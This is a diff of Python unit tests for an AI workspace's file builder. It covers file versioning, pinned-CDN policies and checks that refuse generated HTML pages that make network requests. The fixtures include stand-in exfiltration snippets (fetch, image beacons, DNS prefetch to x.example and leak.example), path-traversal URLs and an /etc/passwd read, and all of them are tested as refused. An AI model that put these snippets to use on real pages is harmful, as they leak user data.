@@ -5,10 +5,16 @@ from __future__ import annotations
 
 import base64
 import json
+import re
 import shutil
 import unittest
 
 R = "sql://" + "a" * 20
+
+
+# the session read Anthropic's frontend-design skill (as Claude does; never required)
+READ_DESIGN = {"type": "tool_call", "name": "plx.skill", "is_error": False,
+               "arguments": {"skill": "frontend-design"}, "result": [{"type": "text", "text": "..."}]}
 
 
 def events(cells=(("Acme", "1200.50", "USD"), ("Beta", "300.00", "USD"))):
@@ -79,7 +85,8 @@ class BuildFile(unittest.TestCase):
         from operator_api import ask_refs, file_build
         self.host = self.host if same_host else Host()
         got = file_build.call(self.host, Reader(), {"code": code, "data": [R],
-                                                    ask_refs.SESSION_RESULTS: events(),
+                                                    ask_refs.SESSION_RESULTS: [
+                                                        *events(), READ_DESIGN],
                                                     **args})
         got.pop("_image_blocks", None)
         return got
@@ -132,6 +139,10 @@ class BuildFile(unittest.TestCase):
             {"type": "tool_call", "name": "plx.build_file", "result": json.dumps(r)}
             for r in (first, again)])
         self.assertEqual(len(made), 1, made)   # the newest copy, once
+        # the older copies are kept as its earlier versions, oldest first, never a second
+        # file: the person's own file, then the first change
+        self.assertEqual([v["download_url"] for v in made[0]["versions"]],
+                         ["/api/instruct/files/f_old", first["kept"][0]["download_url"]])
 
     def test_an_interactive_page_is_kept_with_its_own_frame(self):
         from operator_api import assistant_tools, file_build
@@ -180,6 +191,68 @@ class BuildFile(unittest.TestCase):
 
 @unittest.skipUnless(sandbox_runs() and shutil.which("soffice"),
                      "no sandbox or LibreOffice on this host")
+class MadeSource(unittest.TestCase):
+    """A file made here keeps its program and data, the way an artifact keeps its source: a
+    later edit changes only what is asked and is the same file's next version; another reader
+    never reads the program; an edit that does not apply exactly is refused whole."""
+
+    def test_changes_apply_once_each_or_not_at_all(self):
+        from operator_api import file_build
+        prog = "FREIGHT = 95\nTOTAL = 3325 + FREIGHT\n"
+        got, why = file_build.apply_changes(prog, [{"old": "FREIGHT = 95", "new": "FREIGHT = 120"}])
+        self.assertEqual(got, "FREIGHT = 120\nTOTAL = 3325 + FREIGHT\n")
+        got, why = file_build.apply_changes(prog, [{"old": "FREIGHT", "new": "X"}])
+        self.assertIsNone(got)
+        self.assertIn("2 times", why)
+        got, why = file_build.apply_changes(prog, [{"old": "FREIGHT = 95", "new": "F"},
+                                                  {"old": "absent", "new": "y"}])
+        self.assertIsNone(got)
+        self.assertIn("change 2", why)
+
+    @unittest.skipUnless(sandbox_runs(), "this host does not let bubblewrap make namespaces")
+    def test_an_edit_is_the_next_version_with_only_the_asked_change(self):
+        import tempfile
+        from pathlib import Path
+        from operating.instruct_files import UploadDesk
+        from operator_api import ask_refs, file_build
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        host = Host()
+        desk = UploadDesk(Path(tmp.name))
+        host._uploads = lambda: desk
+        program = ("import json\nd = json.load(open('/work/data/0.json'))\nFREIGHT = '95.00'\n"
+                   "lines = [f'{r[0]} {r[1]}' for r in d['rows']] + ['Freight ' + FREIGHT]\n"
+                   "open('/work/out/quote.txt', 'w').write('\\n'.join(lines))\n")
+        made = file_build.call(host, Reader(), {"code": program, "data": [R],
+                                                ask_refs.SESSION_RESULTS: events(),
+                                                "keep": ["quote.txt"]})
+        made.pop("_image_blocks", None)
+        first = made["kept"][0]
+        self.assertNotIn("program_not_kept", first)
+        handle = "file:" + first["file_id"]
+        # a later turn: nothing of the first answer's reads is in this session
+        later = {ask_refs.SESSION_RESULTS: [], "edit": handle}
+        shown = file_build.call(host, Reader(), later)
+        self.assertEqual((shown["program"], shown["name"]), (program, "quote.txt"))
+        self.assertEqual(shown["data"][0]["result"], R)
+        other = type("Other", (), {"key": "ben"})()
+        self.assertIn("no file you made", file_build.call(host, other, later)["refused"])
+        bad = file_build.call(host, Reader(), {**later, "changes": [{"old": "FREIGHT", "new": "F"}]})
+        self.assertIn("times in the program", bad["refused"])
+        edited = file_build.call(host, Reader(), {
+            **later, "changes": [{"old": "FREIGHT = '95.00'", "new": "FREIGHT = '120.00'"}],
+            "keep": ["quote.txt"]})
+        edited.pop("_image_blocks", None)
+        second = edited["kept"][0]
+        self.assertEqual(second["version_of"], handle)
+        body = desk.store.file_bytes_by_id(second["file_id"])
+        self.assertEqual(body, b"Acme 1200.50\nBeta 300.00\nFreight 120.00")
+        # the edited version keeps its own program: it can be changed again
+        again = file_build.call(host, Reader(), {ask_refs.SESSION_RESULTS: [],
+                                                 "edit": "file:" + second["file_id"]})
+        self.assertIn("FREIGHT = '120.00'", again["program"])
+
+
 class Look(unittest.TestCase):
     """plx.look: any file the person may read, through their own door, seen as they see it:
     each sheet whole (every column, a note column far to the right included), in parts."""
@@ -288,23 +361,217 @@ class Look(unittest.TestCase):
 class Pages(unittest.TestCase):
     """An interactive page never leaves itself and every figure it can show is checked."""
 
-    def test_source_forms_that_navigate_or_run_strings_are_refused(self):
-        from operator_api import page_check
-        for bad in ("<meta http-equiv='refresh' content='0;url=https://x.example/?d=1'>",
-                    "<script>location = 'https://x.example/?' + d</script>",
-                    "<script>window.location.href = u</script>",
-                    "<script>document.location.assign(u)</script>",
-                    "<script>window.name = JSON.stringify(d)</script>",
-                    "<script>eval(s)</script>", "<script>new Function(s)()</script>",
-                    "<script>import('https://x.example/m.js')</script>",
-                    "<script>img.src = 'https://x.example/?' + d</script>",
-                    "<script>f.setAttribute('srcdoc', s)</script>",
-                    "<script>window.open(u)</script>", "<form action=u></form>",
-                    "<script>fetch(u)</script>"):
-            self.assertTrue(page_check.static_problems(bad), bad)
-        fine = ("<script>const rows = []; el.textContent = rows.length; "
-                "th.onclick = () => sort(); a.href_note = 1</script>")
-        self.assertEqual(page_check.static_problems(fine.replace(".href_note = 1", "")), [])
+    @unittest.skipUnless(sandbox_runs(), "this host does not let bubblewrap make namespaces")
+    def test_a_page_is_judged_on_what_it_does_never_on_strings_in_it(self):
+        # Library code names URLs, namespaces and idioms it never uses
+        # (React's error link, SVG namespaces, decimal.js's Function("return this")); only a
+        # request, a navigation, a window or an error the page raises as it runs refuses it
+        import gzip
+        from pathlib import Path
+        from operator_api import ask_refs, file_build
+        if file_build._chromium() is None:
+            self.skipTest("no headless browser here")
+        bundle = gzip.decompress((Path(__file__).parent / "fixtures" /
+                                  "toolchain_check_page.html.gz").read_bytes()).decode("utf-8")
+        named = ("<html><head></head><body><svg></svg><p id=t></p><script>"
+                 "const doc = 'https://react.dev/errors/'; const ns = 'http://www.w3.org/2000/svg';"
+                 "const g = typeof self !== 'undefined' ? self : Function('return this')();"
+                 "const q = {action: 1}; q.action = null; const s = {src: ''}; s.src = 'x';"
+                 "document.getElementById('t').textContent = doc.length + ns.length;"
+                 "</script></body></html>")
+        does = {
+            "fetch.html": "<script>fetch('https://x.example/?d=' + 1)</script>",
+            "beacon.html": "<script>new Image().src = 'https://x.example/p.gif?d=1'</script>",
+            "moves.html": "<script>setTimeout(() => { location.href = 'https://x.example/' }, 10)"
+                          "</script>",
+            "opens.html": "<button onclick=\"window.open('https://x.example/')\">go</button>",
+            "throws.html": "<script>missingThing()</script>",
+            "unpinned.html": '<script src="https://unpkg.com/d3"></script>',
+            "fontquery.html": '<link rel="stylesheet" href="https://fonts.googleapis.com/css2?'
+                              'family=X&text=secret">',
+            # a resource hint resolves a name with no request to see (review 12-15)
+            "hint.html": "<script>const l = document.createElement('link'); "
+                         "l.rel = 'dns-prefetch'; l.href = '//d1.leak.example'; "
+                         "document.head.appendChild(l)</script>",
+            "preconnect.html": '<link rel="preconnect" href="https://pc.leak.example">',
+        }
+        pages = {"bundle.html": bundle, "named.html": named,
+                 **{n: f"<html><head></head><body>{b}</body></html>" for n, b in does.items()}}
+        code = "\n".join(f"open('/work/out/{n}','w').write({p!r})" for n, p in pages.items())
+        got = file_build.call(Host(), Reader(), {
+            "code": code, "data": [R], "keep": list(pages),
+            ask_refs.SESSION_RESULTS: [*events(), READ_DESIGN]})
+        out = {o["name"]: o for o in got["outputs"]}
+        for name in ("bundle.html", "named.html"):
+            self.assertFalse(out[name].get("problems"), (name, out[name].get("problems")))
+            self.assertFalse(out[name].get("page_errors"), (name, out[name].get("page_errors")))
+        self.assertEqual(got["kept"], [], got)   # one refused page holds the whole keep back
+        said = lambda n: " ".join(out[n].get("problems") or [])   # noqa: E731
+        # a request it attempts refuses it, whichever layer stops it (the policy, or the
+        # browser's request log), and the address is named
+        self.assertIn("https://x.example/?d=1", said("fetch.html"))
+        self.assertIn("https://x.example/p.gif?d=1", said("beacon.html"))
+        self.assertIn("https://x.example/", said("moves.html"))   # its navigation, stopped
+        self.assertIn("opens a window", said("opens.html"))
+        self.assertIn("runs clean", said("throws.html"))
+        self.assertIn("missingThing", " ".join(out["throws.html"]["page_errors"]))
+        self.assertIn("https://unpkg.com/d3", said("unpinned.html"))
+        self.assertIn("text=secret", said("fontquery.html"))
+        self.assertIn("hints the browser to reach", said("hint.html"))
+        self.assertIn("d1.leak.example", said("hint.html"))
+        self.assertIn("pc.leak.example", said("preconnect.html"))
+        for name in does:                    # each one refused, none kept
+            self.assertTrue(out[name].get("problems"), name)
+        got = file_build.call(Host(), Reader(), {
+            "code": f"open('/work/out/bundle.html','w').write({bundle!r})", "data": [R],
+            "keep": ["bundle.html"], ask_refs.SESSION_RESULTS: [*events(), READ_DESIGN]})
+        self.assertEqual(len(got["kept"]), 1, got.get("not_kept"))
+
+    def test_only_pinned_libraries_of_the_allowed_cdns_load_and_the_check_runs_their_copies(self):
+        # owner 12-14: libraries from the hosts Claude's artifacts load them from, at a fixed
+        # version; any other address, or a moving version, is refused
+        from operator_api import artifact_cdn, file_build
+        ok = ('<script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js">'
+              '</script><script src="https://unpkg.com/d3@7.9.0/dist/d3.min.js"></script>'
+              '<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/'
+              'tabulator/6.3.0/css/tabulator.min.css">')
+        # a library address that is not one pinned file: never in the policy, never fetched
+        for bad, why in (("https://cdn.jsdelivr.net/npm/chart.js@latest", "fixed version"),
+                         ("https://unpkg.com/d3", "fixed version"),
+                         ("https://cdn.jsdelivr.net/gh/someone/repo@1.0.0/x.js", "fixed version"),
+                         ("https://evil.example/x.js?d=1", "allowed library host"),
+                         ("http://unpkg.com/d3@7.9.0", "allowed library host"),
+                         ("https://unpkg.com/x/s.css", "fixed version")):
+            self.assertEqual(artifact_cdn.csp_sources(f'<script src="{bad}"></script>'), "", bad)
+            self.assertIn(why, artifact_cdn.why_not(bad), bad)
+        # the policy the app frames it with: the pinned versions the page names, never a
+        # whole host, and still no request of its own
+        csp = file_build.artifact_csp(ok)
+        for root in ("https://cdn.jsdelivr.net/npm/chart.js@4.4.1/", "https://unpkg.com/d3@7.9.0/",
+                     "https://cdnjs.cloudflare.com/ajax/libs/tabulator/6.3.0/"):
+            self.assertIn(root, csp)
+        for host in artifact_cdn.HOSTS:
+            self.assertNotRegex(csp, rf"https://{re.escape(host)}(?:[ ;]|$)")
+            self.assertNotIn(f"https://{host}", file_build.ARTIFACT_CSP)
+        self.assertIn("connect-src 'none'", csp)
+        # the check runs the same policy
+        directives = lambda p: {d.strip() for d in p.split(";")}   # noqa: E731
+        self.assertEqual(directives(csp) - directives(file_build.check_csp(ok)),
+                         {"frame-ancestors 'self'", "sandbox allow-scripts"})
+        self.assertFalse(directives(file_build.check_csp(ok)) - directives(csp))
+        # Claude's other published hosts (Anthropic's artifact docs) and Google Fonts
+        more = ('<script src="https://cdn.tailwindcss.com/3.4.16"></script>'
+                '<script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>'
+                '<script src="https://cdn.plot.ly/plotly-2.35.2.min.js"></script>'
+                '<link rel="preconnect" href="https://fonts.googleapis.com">'
+                '<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>'
+                '<link href="https://fonts.googleapis.com/css2?family=Fraunces:wght@400;700'
+                '&amp;family=Inter+Tight&amp;display=swap" rel="stylesheet">'
+                "<style>@import url('https://fonts.googleapis.com/css2?family=Space+Mono');"
+                "</style>")
+        policy = dict(d.strip().split(" ", 1) for d in file_build.artifact_csp(more).split(";")
+                      if " " in d.strip())
+        self.assertIn("https://cdn.tailwindcss.com/3.4.16", policy["script-src"].split())
+        self.assertIn("https://fonts.googleapis.com/css2", policy["style-src"].split())
+        self.assertIn("https://fonts.gstatic.com", policy["font-src"].split())
+        self.assertNotIn("fonts.g", policy["script-src"])
+        for bad in ("https://cdn.tailwindcss.com", "https://code.jquery.com/jquery-latest.min.js",
+                    "https://cdn.plot.ly/plotly-latest.min.js"):
+            self.assertEqual(artifact_cdn.csp_sources(f'<script src="{bad}"></script>'), "", bad)
+            self.assertIsNone(artifact_cdn.within(bad, artifact_cdn.sources(more)), bad)
+        # what the check's browser is answered with: only what the page's own policy allows
+        named = artifact_cdn.sources(ok + more)
+        for asked, got in (
+                ("https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js?v=1",
+                 "https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js"),
+                ("https://cdnjs.cloudflare.com/ajax/libs/tabulator/6.3.0/fonts/a.woff2",
+                 "https://cdnjs.cloudflare.com/ajax/libs/tabulator/6.3.0/fonts/a.woff2"),
+                ("https://fonts.gstatic.com/s/fraunces/v31/a.woff2",
+                 "https://fonts.gstatic.com/s/fraunces/v31/a.woff2"),
+                ("https://cdn.jsdelivr.net/npm/evil@1.0.0/x.js", None),
+                ("https://unpkg.com/d3@7.9.1/dist/d3.min.js", None),
+                ("https://cdn.tailwindcss.com/3.4.17", None),
+                ("https://fonts.googleapis.com/css2?family=Other", "https://fonts.googleapis."
+                 "com/css2?family=Other"),
+                ("https://x.example/?d=1", None)):
+            self.assertEqual(artifact_cdn.within(asked, named), got, asked)
+        self.assertIsNone(artifact_cdn.within("https://fonts.gstatic.com/s/fraunces/v31/a.woff2",
+                                              artifact_cdn.sources(ok)))
+
+    def test_the_people_a_kept_office_file_names_are_read_from_its_text(self):
+        # review 12-14: a .docx/.pptx is a compressed package; its raw bytes hide the
+        # addresses it names, so the people recorded with it (cleared again before an
+        # upload or a send) were missed
+        import re
+        from operating import plain_files
+        from operator_api import file_build
+        address = re.compile(r"[\w.+-]+@[\w-]+(?:\.[\w-]+)+")
+        for kind in ("docx", "pptx", "xlsx"):
+            data = plain_files.document(kind, "# Note\nAsk pat@plx.example and ZED@Plx.Example")
+            self.assertNotIn(b"pat@plx.example", data)          # compressed: not in the bytes
+            self.assertEqual(file_build.named_people(f"n.{kind}", data, address),
+                             ["pat@plx.example", "zed@plx.example"], kind)
+        self.assertEqual(file_build.named_people("p.html", b"<p>mail lee@plx.example</p>",
+                                                 address), ["lee@plx.example"])
+        with self.assertLogs("operator_api.file_build", "WARNING"):
+            self.assertEqual(file_build.named_people("x.docx", b"PK\x03\x04 broken", address), [])
+
+    def test_a_library_address_that_escapes_its_pinned_version_is_refused(self):
+        # review 12-14: raw-text matching let "..", escapes, a partial version and a
+        # scheme-relative address through, under a policy that allowed whole hosts
+        from operator_api import artifact_cdn
+        for bad in ("https://cdn.jsdelivr.net/npm/a@1.0.0/../../gh/evil/r@main/x.js",
+                    "https://cdn.jsdelivr.net/npm/a@1.0.0/%2e%2e/%2e%2e/gh/evil/r@main/x.js",
+                    "https://cdn.jsdelivr.net/npm/a@1.0.0/x%2fy.js",
+                    "https://cdn.jsdelivr.net/npm/a@1.0.0\\..\\..\\gh\\e\\x.js",
+                    "https://cdn.jsdelivr.net/npm/a@1.0.0/./x.js",
+                    "https://cdn.jsdelivr.net/npm/a@1.0.0//x.js",
+                    "https://unpkg.com/lodash@1.2/x.js",          # a floating version
+                    "https://unpkg.com/lodash@1.2.3",             # no file: a redirect
+                    "https://unpkg.com/lodash@1.2.3/x.js?module",
+                    "https://cdn.jsdelivr.net:8443/npm/a@1.0.0/x.js",
+                    "https://u@cdn.jsdelivr.net/npm/a@1.0.0/x.js",
+                    "https://cdnjs.cloudflare.com/ajax/libs/x/1.2/x.js"):
+            self.assertFalse(artifact_cdn.pinned(bad), bad)
+            page = f'<script src="{bad}"></script>'
+            self.assertEqual(artifact_cdn.csp_sources(page), "", bad)
+            with self.assertRaises(OSError):
+                artifact_cdn.fetch(bad)
+        for good in ("https://cdn.jsdelivr.net/npm/@observablehq/plot@0.6.16/dist/plot.umd.min.js",
+                     "https://cdn.jsdelivr.net/npm/katex@0.16.9-rc.1/dist/katex.min.css"):
+            self.assertTrue(artifact_cdn.pinned(good), good)
+
+    def test_a_library_fetched_to_check_a_page_is_bounded_in_size(self):
+        import io
+        import tempfile
+        from unittest import mock
+        from operator_api import artifact_cdn
+        url = "https://unpkg.com/big@1.0.0/x.js"
+
+        class Got(io.BytesIO):
+            headers: dict = {}
+
+            def geturl(self):
+                return url
+
+            def __enter__(self):
+                return self
+
+            def __exit__(self, *a):
+                return False
+        with tempfile.TemporaryDirectory() as tmp, \
+                mock.patch.dict("os.environ", {"PLX_BUILD_DIR": tmp}), \
+                mock.patch.object(artifact_cdn, "MAX_BYTES", 10), \
+                mock.patch("urllib.request.urlopen", return_value=Got(b"x" * 11)):
+            with self.assertRaisesRegex(OSError, "over 10 bytes"):
+                artifact_cdn.fetch(url)
+        moved = Got(b"x")
+        moved.geturl = lambda: "https://cdn.jsdelivr.net/gh/evil/r@main/x.js"
+        with tempfile.TemporaryDirectory() as tmp, \
+                mock.patch.dict("os.environ", {"PLX_BUILD_DIR": tmp}), \
+                mock.patch("urllib.request.urlopen", return_value=moved):
+            with self.assertRaisesRegex(OSError, "not pinned"):
+                artifact_cdn.fetch(url)
 
     @unittest.skipUnless(sandbox_runs(), "this host does not let bubblewrap make namespaces")
     def test_a_page_is_used_before_it_is_kept(self):
@@ -316,9 +583,52 @@ class Pages(unittest.TestCase):
                 "'<p>' + (777.77) + '</p>')\">more</button></body></html>")
         got = file_build.call(Host(), Reader(), {
             "code": f"open('/work/out/p.html','w').write({page!r})", "data": [R],
-            "keep": ["p.html"], ask_refs.SESSION_RESULTS: events()})
+            "keep": ["p.html"], ask_refs.SESSION_RESULTS: [*events(), READ_DESIGN]})
         said = got["not_kept"]
         self.assertIn("leaves the page", said)
+
+    @unittest.skipUnless(sandbox_runs(), "this host does not let bubblewrap make namespaces")
+    def test_a_page_runs_with_its_libraries_and_what_goes_wrong_is_said(self):
+        # the check's browser has no network: a library the page names is fetched by the host
+        # and answers it; an error the page throws is said to the model and the page is not
+        # kept until it runs clean (12-15: a broken dashboard reached the person)
+        from unittest import mock
+        from operator_api import artifact_cdn, ask_refs, file_build
+        if file_build._chromium() is None:
+            self.skipTest("no headless browser here")
+        lib = "https://cdn.jsdelivr.net/npm/tiny-lib@1.0.0/dist/tiny.js"
+        asked = []
+
+        def fetch(url):
+            asked.append(url)
+            if url == lib:
+                return b"window.Tiny = {n: 41};"
+            raise OSError("not on this CDN")
+        page = (f'<html><head><script src="{lib}"></script></head><body><p id=n></p><script>'
+                "document.getElementById('n').textContent = Tiny.n + 1; missingThing();"
+                "</script></body></html>")
+        gone = page.replace("tiny-lib@1.0.0", "gone-lib@1.0.0")
+        with mock.patch.object(artifact_cdn, "fetch", side_effect=fetch):
+            got = file_build.call(Host(), Reader(), {
+                "code": f"open('/work/out/p.html','w').write({page!r})\n"
+                        f"open('/work/out/g.html','w').write({gone!r})", "data": [R],
+                "keep": ["p.html"], ask_refs.SESSION_RESULTS: [*events(), READ_DESIGN]})
+        self.assertIn(lib, asked)
+        self.assertEqual(got["kept"], [], got)
+        self.assertIn("missingThing", got["not_kept"])
+        out = {o["name"]: o for o in got["outputs"]}
+        self.assertTrue(any("missingThing" in e for e in out["p.html"]["page_errors"]))
+        self.assertTrue(any("runs clean" in p for p in out["p.html"]["problems"]))
+        # a library that cannot be had: whether the page leaves itself is not known
+        self.assertTrue(any("could not be fetched" in p for p in out["g.html"]["problems"]))
+        # fixed, the same page is kept, and only that build's copy is
+        fixed = page.replace(" missingThing();", "")
+        with mock.patch.object(artifact_cdn, "fetch", side_effect=fetch):
+            got = file_build.call(Host(), Reader(), {
+                "code": f"open('/work/out/p.html','w').write({fixed!r})", "data": [R],
+                "keep": ["p.html"], ask_refs.SESSION_RESULTS: [*events(), READ_DESIGN]})
+        self.assertEqual(len(got["kept"]), 1, got)
+        self.assertNotIn("page_errors", got["outputs"][0])
 
 
 class Passed(unittest.TestCase):
@@ -333,6 +643,87 @@ class Passed(unittest.TestCase):
         self.assertEqual(got[0][ask_refs.SESSION_RESULTS], events())   # the host's, not given
 
 
+class PagePackages(unittest.TestCase):
+    def test_the_bundled_stack_is_said_only_where_the_shell_has_the_toolchain(self):
+        # a capability said as it is on this host (``file_build.spec``): never where the
+        # sandbox cannot be made or no valid toolchain is bound, and never a style
+        from unittest import mock
+        from operating import ask_shell
+        from operator_api import file_build
+        bound = (("/s", ("store/v10/projects",)), "")
+        for shell, web, said in (((True, ""), bound, True), ((False, "no bwrap"), bound, False),
+                                 ((True, ""), (None, "none installed"), False)):
+            with mock.patch.object(ask_shell, "available", return_value=shell), \
+                    mock.patch.object(ask_shell, "web_toolchain", return_value=web):
+                text = file_build.spec()["description"]
+            self.assertEqual(file_build.PAGE_PACKAGES in text, said)
+            self.assertEqual(file_build.PAGE_NO_PACKAGES in text, not said)
+            self.assertIn(file_build.PAGE_LINE, text)
+
+
+class ClaudesWayOffered(unittest.TestCase):
+    """Claude's way of making a file is offered, never enforced (owner 12-08: the model decides,
+    no step is forced): the tool says to read the skill for the kind of file, to look at every
+    page as the person will before handing it over, to carry a judgment call into the file and
+    the company's logo on what goes out in its name; a file is kept whether or not the session
+    read a skill or looked."""
+
+    def test_the_way_is_said_and_nothing_is_held_back_for_it(self):
+        import os
+        import tempfile
+        from unittest import mock
+        from operating import ask_shell
+        from operator_api import file_build
+        said = file_build.SPEC["description"]
+        self.assertIn(file_build.KEEP_LINE, said)
+        for words in ("plx.skill", "look at what you made", "judgment call", "company-logo"):
+            self.assertIn(words, file_build.KEEP_LINE)
+        self.assertIn("plx-look", ask_shell.DESCRIPTION)
+        for gone in ("design_first", "skill_first", "look_first", "READ_FIRST"):
+            self.assertFalse(hasattr(file_build, gone), gone)
+        # kept with no skill read and nothing looked at: the session's own choice
+        folder = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, folder, True)
+        files = []
+        for name, data in (("n.csv", b"a,b\n1,2\n"), ("memo.docx", b"PK not really")):
+            path = os.path.join(folder, name)
+            with open(path, "wb") as fh:
+                fh.write(data)
+            files.append({"name": name, "path": path})
+        host = Host()
+        with mock.patch.object(file_build, "_private_file", return_value=""):
+            got = file_build.give(host, Reader(), {"files": files}, events())
+        self.assertEqual([k["name"] for k in got["kept"]], ["n.csv", "memo.docx"], got)
+        self.assertNotIn("not_kept", got)
+
+    def test_a_csv_is_drawn_as_a_sheet_when_looked_at(self):
+        # the workspace's plx-look draws a CSV as a sheet; plx.build_file and plx.look the same
+        from operator_api import file_build
+        self.assertIn("csv", file_build.SHEETS)
+        self.assertIn("csv", file_build.OFFICE)
+
+
+class Guides(unittest.TestCase):
+    def test_each_skill_answers_its_own_files_and_nothing_outside_it(self):
+        # Anthropic's public skills, read on demand as Claude reads them: each offered skill
+        # answers its SKILL.md and files inside it; another skill, a path out of the skill
+        # or a missing file is refused, never answered with another file
+        from operator_api import file_build
+        names = file_build.GUIDE_SPEC["inputSchema"]["properties"]["skill"]["enum"]
+        self.assertTrue({"xlsx", "docx", "pptx", "pdf", "frontend-design"} <= set(names))
+        for name in names:
+            got = file_build.guide({"skill": name})
+            self.assertEqual((got["skill"], got["file"]), (name, "SKILL.md"))
+            self.assertIn(f"name: {name}", got["text"])
+        self.assertIn("text", file_build.guide({"skill": "pdf", "file": "REFERENCE.md"}))
+        for bad in ({"skill": "zip"}, {"skill": ["xlsx"]}, {},
+                    {"skill": "pdf", "file": "../xlsx/SKILL.md"},
+                    {"skill": "pdf", "file": "/etc/passwd"}, {"skill": "pdf", "file": "nope.md"}):
+            got = file_build.guide(bad)
+            self.assertIn("refused", got, bad)
+            self.assertNotIn("text", got, bad)
+
+
 class Images(unittest.TestCase):
     def test_every_rendered_page_reaches_the_model(self):
         from operating.agent_session import _local_content
@@ -345,3 +736,149 @@ class Images(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class FileVersions(unittest.TestCase):
+    """A file fixed or edited again is that file's next version, never a second file
+    (12-15: a page saved with a script error, rebuilt under another name, and "ignore the
+    other file"): the workspace gives it naming the file it replaces, only one the person
+    may open; it fetches any file the person may read through the same door; and a turn is
+    told the files its chat made, each once at its latest version."""
+
+    def _private(self, name, data):
+        import os
+        import tempfile
+        folder = tempfile.mkdtemp()   # 0700, this user's: what the session host reads out
+        self.addCleanup(shutil.rmtree, folder, True)
+        path = os.path.join(folder, name)
+        with open(path, "wb") as fh:
+            fh.write(data)
+        return path
+
+    def test_a_given_file_names_the_file_it_replaces_and_the_answer_shows_it_once(self):
+        from unittest import mock
+        from operator_api import assistant_tools, doc_layout, file_build
+        host, opened = Host(), []
+
+        def door(backend, reader, handle, text=True):
+            opened.append((reader.key, handle))
+            if handle != "file:f_" + "1".zfill(24):
+                raise doc_layout.Unopened({"error": {"code": "not_found", "message": "not one of yours"}})
+            return "dash.csv", b"a\n"
+        with mock.patch.object(doc_layout, "_opened", door):
+            first = file_build.give(host, Reader(), {"files": [
+                {"name": "dash.csv", "path": self._private("dash.csv", b"a,b\n1,2\n")}]})
+            again = file_build.give(host, Reader(), {"files": [
+                {"name": "dashboard_fixed.csv", "path": self._private("x.csv", b"a,b\n1,3\n"),
+                 "version_of": first["kept"][0]["download_url"].replace(
+                     "/api/instruct/files/", "file:")}]})
+            # a file the person may not open, or no file of the Ask's: refused, nothing kept
+            for older in ("file:f_" + "9".zfill(24), "sharepoint://x/y.csv", "file:../f_1"):
+                before = len(host.up.kept)
+                got = file_build.give(host, Reader(), {"files": [
+                    {"name": "z.csv", "path": self._private("z.csv", b"z\n"),
+                     "version_of": older}]})
+                self.assertEqual((got["kept"], len(host.up.kept)), ([], before), got)
+                self.assertIn("z.csv", got["not_kept"])
+        self.assertEqual(again["kept"][0]["version_of"], "file:f_" + "1".zfill(24))
+        self.assertIn(("ana", "file:f_" + "9".zfill(24)), opened)   # as the person
+        made = assistant_tools.documents([
+            {"type": "tool_call", "name": "plx.shell", "result": json.dumps(r)}
+            for r in (first, again)])
+        self.assertEqual([(d["name"], [v["download_url"] for v in d.get("versions", [])])
+                          for d in made],
+                         [("dashboard_fixed.csv", [first["kept"][0]["download_url"]])])
+        # a version of a file an earlier turn made: that file is its earlier version
+        later = assistant_tools.documents([
+            {"type": "tool_call", "name": "plx.shell", "result": json.dumps(again)}])
+        self.assertEqual(later[0]["versions"], [{"download_url": first["kept"][0][
+            "download_url"]}])
+
+    def test_a_new_version_of_an_earlier_turns_file_keeps_its_whole_chain(self):
+        # 12-15 walk: turn 1 built a page twice (v1, v2); turn 2 edited v2 from the shell and
+        # the switcher showed only v2 and the edit, v1 gone from the answer
+        from operator_api import assistant_tools, file_build
+        f = lambda n: "/api/instruct/files/f_" + str(n).zfill(24)   # noqa: E731
+        seen = []
+
+        class Backend:
+            def _sp_chat_details(self, reader, artifact_id):
+                seen.append((reader.key, artifact_id))
+                return [{"documents": [
+                    {"name": "rev.html", "kind": "html", "size": 5,
+                     "download_url": f(2), "artifact_url": f(2) + "/artifact.html",
+                     "versions": [{"download_url": f(1), "name": "rev.html", "size": 4,
+                                   "artifact_url": f(1) + "/artifact.html"}]},
+                    {"name": "junk", "download_url": "https://elsewhere/x"},
+                    "not a document"]}]
+        chains = file_build.chat_versions(Backend(), Reader(), "c1")
+        self.assertEqual(seen, [("ana", "chat:c1")])   # the person's own chat, nothing else
+        self.assertEqual(list(chains), [f(2)])
+        edit = {"kept": [{"name": "rev.html", "kind": "html", "size": 6, "download_url": f(3),
+                          "artifact_url": f(3) + "/artifact.html",
+                          "version_of": "file:f_" + "2".zfill(24)}]}
+        events = [{"type": "tool_call", "name": "plx.shell", "result": json.dumps(edit)}]
+        made = assistant_tools.documents(events, chains)
+        self.assertEqual([(d["download_url"], [v["download_url"] for v in d["versions"]])
+                          for d in made], [(f(3), [f(1), f(2)])])
+        self.assertEqual(made[0]["versions"][0]["artifact_url"], f(1) + "/artifact.html")
+        # a file no answer of this chat showed: known by itself only, never guessed
+        self.assertEqual([v["download_url"] for v in assistant_tools.documents(
+            events, {})[0]["versions"]], [f(2)])
+        # what the answer carries is a valid answer document
+        from operator_api import models as m
+        m.AskDocument(**made[0])
+        self.assertEqual(file_build.chat_versions(object(), Reader(), "c1"), {})
+
+    def test_the_workspace_fetches_a_file_through_the_persons_door_whole(self):
+        from unittest import mock
+        from operator_api import doc_layout, file_build
+
+        def door(backend, reader, handle, text=True):
+            if reader.key != "ana" or handle != "file:f_a":
+                raise doc_layout.Unopened({"error": {"code": "not_found", "message": "not one of yours"}})
+            return "page.html", data
+        for n in (1, 10, 60):   # pieces: none lost, none doubled
+            data = bytes(range(256)) * n
+            got, offset = b"", 0
+            with mock.patch.object(doc_layout, "_opened", door), \
+                    mock.patch.object(file_build, "FETCH_PIECE", 1000):
+                while True:
+                    piece = file_build.fetch(Host(), Reader(), {"file": "file:f_a",
+                                                                "offset": offset})
+                    got += base64.b64decode(piece["data"])
+                    offset += len(base64.b64decode(piece["data"]))
+                    if piece["eof"]:
+                        break
+                refused = file_build.fetch(Host(), Reader(), {"file": "file:f_b"})
+                unknown = file_build.fetch(Host(), Reader(), {"file": "file:f_a", "path": "/"})
+            self.assertEqual((got, piece["name"], piece["size"]), (data, "page.html", len(data)))
+            self.assertIn("not one of yours", refused["refused"])
